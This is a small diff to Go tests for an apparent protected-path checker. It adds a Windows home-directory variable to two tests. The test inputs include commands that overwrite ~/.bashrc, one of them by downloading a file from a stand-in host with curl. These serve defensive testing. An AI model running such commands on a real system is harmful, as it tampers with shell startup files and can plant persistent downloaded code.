@@ -72,6 +72,7 @@ func TestRulesSeeEverySubstitution(t *testing.T) {
 // A protected path is protected however the redirection to it is spelled.
 func TestProtectedPathsSeeEveryRedirection(t *testing.T) {
 	t.Setenv("HOME", "/home/dev")
+	t.Setenv("USERPROFILE", "/home/dev") // the home directory on Windows
 	p := NewProtected(nil)
 	for _, cmd := range []string{
 		"echo x 1<>~/.bashrc",
@@ -88,6 +89,7 @@ func TestProtectedPathsSeeEveryRedirection(t *testing.T) {
 // An output option writes a protected path as surely as a > does.
 func TestProtectedPathsSeeOutputOptions(t *testing.T) {
 	t.Setenv("HOME", "/home/dev")
+	t.Setenv("USERPROFILE", "/home/dev") // the home directory on Windows
 	p := NewProtected(nil)
 	for _, cmd := range []string{
 		"curl -o ~/.bashrc https://x.test/a",
